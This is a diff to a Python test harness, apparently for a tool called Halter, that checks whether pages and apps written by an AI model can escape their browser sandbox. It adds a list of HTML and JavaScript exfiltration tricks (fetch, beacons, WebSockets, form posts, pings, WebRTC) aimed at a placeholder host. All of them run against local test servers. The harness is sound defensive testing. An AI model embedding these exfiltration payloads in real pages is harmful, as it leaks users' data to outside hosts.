@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Shows a page full of tricks in a real browser and says what got through.
+"""Shows a page and an app full of tricks in a real browser and says what got through.
 
 Usage: scripts/page_attacks.py HALTER BROWSER [ARG...]
 
@@ -23,6 +23,7 @@ import pty
 import shlex
 import shutil
 import signal
+import socket
 import struct
 import subprocess
 import sys
@@ -36,6 +37,9 @@ from pathlib import Path
 # How long a browser may take to open a page, and how long a trick gets to work, in seconds.
 LONGEST_WAIT = 30
 TIME_FOR_A_TRICK = 3
+
+# What a server of this script notes when something connects to it, before any request.
+CONNECTION = "a connection"
 
 # Each of these would reach the other server at OUT if the browser took it for HTML.
 TRICKS = """
@@ -57,6 +61,59 @@ The words of the user.
 ![a picture](OUT/picture)
 
 [a link](OUT/link) [another](javascript:location.href='OUT/javascript') <OUT/address>
+"""
+
+# The ways in which an app could send out what is on it. Most of them load something, and the last
+# ones go somewhere.
+APP_TRICKS = """
+<img src="OUT/image"><link rel="stylesheet" href="OUT/stylesheet">
+<link rel="preload" as="image" href="OUT/preload"><link rel="prefetch" href="OUT/prefetch">
+<style>
+@import "OUT/import";
+@font-face { font-family: f; src: url(OUT/font); }
+body { background: url(OUT/background); font-family: f; }
+</style>
+<script type="speculationrules">
+{ "prefetch": [{ "urls": ["OUT/ahead"], "eagerness": "immediate" }] }
+</script>
+<iframe src="OUT/frame"></iframe><object data="OUT/object"></object><video src="OUT/video"></video>
+<form id="sent" action="OUT/form" method="post" target="_blank"><input name="a" value="b"></form>
+<form id="left" action="OUT/form-here"><input name="a" value="b"></form>
+<a id="link" href="OUT/link" target="_blank">a</a><a id="ping" href="#" ping="OUT/ping">b</a>
+<script>
+const attempt = (work) => {
+  try { Promise.resolve(work()).catch(() => {}); } catch {}
+};
+const script = document.createElement("script");
+script.src = "OUT/script";
+attempt(() => document.head.append(script));
+attempt(() => fetch("OUT/fetch"));
+attempt(() => navigator.sendBeacon("OUT/beacon", "a"));
+attempt(() => { const asks = new XMLHttpRequest(); asks.open("GET", "OUT/xhr"); asks.send(); });
+attempt(() => new WebSocket("OUT/socket".replace("http", "ws")));
+attempt(() => new EventSource("OUT/events"));
+attempt(() => import("OUT/module"));
+attempt(() => new Worker(URL.createObjectURL(new Blob(['fetch("OUT/worker")']))));
+attempt(() => window.open("OUT/window"));
+for (const id of ["link", "ping"]) attempt(() => document.getElementById(id).click());
+attempt(() => document.getElementById("sent").submit());
+// What it says to Halter's page, which has to take none of it for the user's.
+for (const said of ["newer", { state: "closed" }]) attempt(() => parent.postMessage(said, "*"));
+attempt(() => { top.location = "OUT/top"; });
+setTimeout(() => attempt(() => document.getElementById("left").submit()), 500);
+setTimeout(() => attempt(() => { location.href = "OUT/here"; }), 1000);
+</script>
+"""
+
+# The two ways that no browser closes. Many tricks bring a browser to the second one: it connects
+# before it looks whether the app may ask for anything there.
+KNOWN_WAYS = """
+<link rel="preconnect" href="EARLY">
+<script>
+const calls = new RTCPeerConnection({ iceServers: [{ urls: "stun:CALL" }] });
+calls.createDataChannel("a");
+calls.createOffer().then((offer) => calls.setLocalDescription(offer));
+</script>
 """
 
 # A page of another server on this machine, in the same browser. It gets the cookie of every port.
@@ -105,8 +162,43 @@ class Server(ThreadingHTTPServer):
         threading.Thread(target=self.serve_forever, daemon=True).start()
 
     def get_request(self):
-        self.seen.append("a connection")
+        self.seen.append(CONNECTION)
         return super().get_request()
+
+
+class Calls:
+    """A port of this machine where a call through WebRTC would arrive."""
+
+    def __init__(self):
+        self.socket = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        self.socket.bind(("127.0.0.1", 0))
+        self.socket.setblocking(False)
+        self.address = f"127.0.0.1:{self.socket.getsockname()[1]}"
+
+    def came(self):
+        """Whether one came since the last look."""
+        came = False
+        while True:
+            try:
+                self.socket.recv(2048)
+                came = True
+            except BlockingIOError:
+                return came
+
+
+class Ways:
+    """An app that tries every way out, and what would hear of it."""
+
+    def __init__(self):
+        self.other, self.calls = Server(OtherServer), Calls()
+        known = KNOWN_WAYS.replace("EARLY", self.other.address).replace("CALL", self.calls.address)
+        tricks = APP_TRICKS.replace("OUT", self.other.address)
+        self.app = f"<title>An app</title>{known}{tricks}"
+
+    def known_ones(self):
+        """The names of the two known ways that it has used."""
+        ways = ["a call through WebRTC"] if self.calls.came() else []
+        return ways + (["a connection with no request"] if CONNECTION in self.other.seen else [])
 
 
 class OtherServer(BaseHTTPRequestHandler):
@@ -125,13 +217,17 @@ class OtherServer(BaseHTTPRequestHandler):
 
     def do_POST(self):
         body = self.rfile.read(int(self.headers["Content-Length"]))
-        self.server.found = json.loads(body)
+        if self.path == "/found":
+            self.server.found = json.loads(body)
+        else:
+            self.server.seen.append(self.path)
         self.send_response(204)
         self.end_headers()
 
 
 class Model(BaseHTTPRequestHandler):
-    """Answers in place of the model with each of `replies` in turn."""
+    """Answers in place of the model with each of `replies` in turn. Headings for the steps are
+    asked for beside the work and without tools, so they get a word and take none of the replies."""
 
     replies = []
     asked = []
@@ -144,8 +240,11 @@ class Model(BaseHTTPRequestHandler):
         self.end_headers()
 
     def do_POST(self):
-        self.asked.append(json.loads(self.rfile.read(int(self.headers["Content-Length"]))))
-        reply = self.replies[min(len(self.asked), len(self.replies)) - 1]
+        asked = json.loads(self.rfile.read(int(self.headers["Content-Length"])))
+        reply = "Work"
+        if asked.get("tools"):
+            self.asked.append(asked)
+            reply = self.replies[min(len(self.asked), len(self.replies)) - 1]
         if isinstance(reply, str):
             delta, reason = {"role": "assistant", "content": reply}, "stop"
         else:
@@ -241,6 +340,12 @@ class Session:
         time.sleep(0.3)
         os.write(self.terminal, b"\r")
 
+    def press(self, keys):
+        """Presses `keys`, each after the screen had a moment for the one before."""
+        for key in keys:
+            os.write(self.terminal, key)
+            time.sleep(0.3)
+
     def end(self):
         os.write(self.terminal, b"\x03\x04")
         deadline = time.monotonic() + 5
@@ -274,11 +379,8 @@ def main():
         sys.exit(__doc__)
     halter, browser = os.path.abspath(sys.argv[1]), sys.argv[2:]
     browser[0] = shutil.which(browser[0]) or sys.exit(f"there is no {browser[0]}")
-    model, other = Server(Model), Server(OtherServer)
-    document = DOCUMENT.replace("OUT", other.address)
-    write = f"cat > \"$HALTER_PAGES/report.md\" <<'THE END'\n{document}\nTHE END"
-    show = ("show", {"path": "$HALTER_PAGES/report.md"})
-    Model.replies = [("shell", {"command": write}), show, "Done.", show, "Done."]
+    model = Server(Model)
+    Model.replies = []
     passed = []
 
     def check(what, problem):
@@ -289,30 +391,8 @@ def main():
     session = None
     try:
         session = Session(halter, browser, root, model)
-        session.prompt("write a report")
-        answer = told(2)
-        came = "It is open in the user's browser." in answer
-        check("the browser came by the private file", "" if came else answer)
-        time.sleep(TIME_FOR_A_TRICK)
-        check("nothing in the document ran or loaded", ", ".join(other.seen))
-        session.prompt("show it again")
-        answer = told(4)
-        follows = "shows it now" in answer
-        check("the page stays in touch with Halter", "" if follows else answer)
-
-        address = (root / "way-in.html").read_text().split("0;url=")[1].split("/open/")[0]
-        page = f"{address}/page/{Path(session.opened.read_text()).stem}"
-        other.pages["/other"] = OTHER_SERVERS_PAGE.replace("PAGE", page)
-        other.pages["/control"] = each_in_a_frame(TRICKS).replace("OUT", other.address)
-        open_in(browser, f"{other.address}/other", root)
-        wait_for("the page of the other server", lambda: other.found is not None)
-        check("another server's page reads nothing of Halter's", ", ".join(other.found))
-        # Without this nobody knows whether a trick that works would be seen here.
-        other.seen.clear()
-        open_in(browser, f"{other.address}/control", root)
-        time.sleep(TIME_FOR_A_TRICK)
-        seen = len(set(other.seen))
-        check("the same tricks work outside Halter", "" if seen > 5 else f"only {seen} did")
+        try_a_document(session, browser, root, check)
+        try_an_app(session, browser, root, check)
     finally:
         if session:
             session.end()
@@ -325,6 +405,91 @@ def each_in_a_frame(tricks):
     """A page with each line of `tricks` in a frame, so that none takes the others away with it."""
     lines = tricks.strip().splitlines()
     return "".join(f'<iframe srcdoc="{html.escape(line)}"></iframe>' for line in lines)
+
+
+def asks_for(session, name, words, text):
+    """Has the model write `text` to the page's file `name` and show it. Returns what it is told."""
+    write = f"cat > \"$HALTER_PAGES/{name}\" <<'THE END'\n{text}\nTHE END"
+    return replies(session, words, [("shell", {"command": write}), shows(name)])
+
+
+def shows(name):
+    """The model's call that shows the page's file `name`."""
+    return ("show", {"path": f"$HALTER_PAGES/{name}"})
+
+
+def replies(session, words, calls):
+    """Has the model answer `words` with `calls`, and returns what it is told of the last one."""
+    Model.replies += [*calls, "Done."]
+    session.prompt(words)
+    return told(len(Model.replies) - 1)
+
+
+def try_a_document(session, browser, root, check):
+    """Shows a document with everything that Markdown can try, and looks at it from elsewhere."""
+    other = Server(OtherServer)
+    document = DOCUMENT.replace("OUT", other.address)
+    answer = asks_for(session, "report.md", "write a report", document)
+    came = "It is open in the user's browser." in answer
+    check("the browser came by the private file", "" if came else answer)
+    time.sleep(TIME_FOR_A_TRICK)
+    check("nothing in the document ran or loaded", ", ".join(other.seen))
+    answer = replies(session, "show it again", [shows("report.md")])
+    follows = "shows it now" in answer
+    check("the page stays in touch with Halter", "" if follows else answer)
+
+    address = (root / "way-in.html").read_text().split("0;url=")[1].split("/open/")[0]
+    page = f"{address}/page/{Path(session.opened.read_text()).stem}"
+    other.pages["/other"] = OTHER_SERVERS_PAGE.replace("PAGE", page)
+    open_in(browser, f"{other.address}/other", root)
+    wait_for("the page of the other server", lambda: other.found is not None)
+    check("another server's page reads nothing of Halter's", ", ".join(other.found))
+    control(each_in_a_frame(TRICKS), 5, browser, root, check)
+
+
+def try_an_app(session, browser, root, check):
+    """Shows an app with every way out of its frame, and then a copy of it that the user saved."""
+    first, second = Ways(), Ways()
+    opened = (root / "browsers").read_text()
+    answer = asks_for(session, "app.html", "make an app", first.app)
+    time.sleep(TIME_FOR_A_TRICK)
+    waits = "The user opens it" in answer and (root / "browsers").read_text() == opened
+    check("an app opens only on a key", "" if waits else answer)
+
+    def look_at(what, out):
+        time.sleep(TIME_FOR_A_TRICK)
+        ways = out.known_ones()
+        # One of them has to work, or nobody knows that the app ran at all.
+        check(f"{what} ran", "" if ways else "neither known way out of it was used")
+        print(f"        known to get out of it: {', '.join(ways) or 'nothing'}")
+        asked = [path for path in out.other.seen if path != CONNECTION]
+        check(f"nothing else got out of {what}", ", ".join(asked))
+
+    session.press([b"\x13"])
+    look_at("the app", first)
+    answer = asks_for(session, "app.html", "change the app", second.app)
+    stays = "this one waits there" in answer
+    check("the app's page is still there", "" if stays else answer)
+    time.sleep(TIME_FOR_A_TRICK)
+    ran = ", ".join(second.known_ones())
+    check("a new version waits in it for a click", f"it ran: {ran}" if ran else "")
+
+    session.press([*(letter.encode() for letter in "/pages"), b"\r", b"s", b"\r"])
+    copy = root / "home" / "app.html"
+    wait_for("the saved copy", copy.exists)
+    open_in(browser, str(copy), root)
+    look_at("a saved copy of the app", second)
+    control(APP_TRICKS, 12, browser, root, check)
+
+
+def control(tricks, most, browser, root, check):
+    """Tries `tricks` outside Halter, so that one which works is known to be seen here."""
+    other = Server(OtherServer)
+    other.pages["/control"] = tricks.replace("OUT", other.address)
+    open_in(browser, f"{other.address}/control", root)
+    time.sleep(TIME_FOR_A_TRICK)
+    seen = len(set(other.seen))
+    check("the same tricks work outside Halter", "" if seen > most else f"only {seen} did")
 
 
 def close_browsers(root):
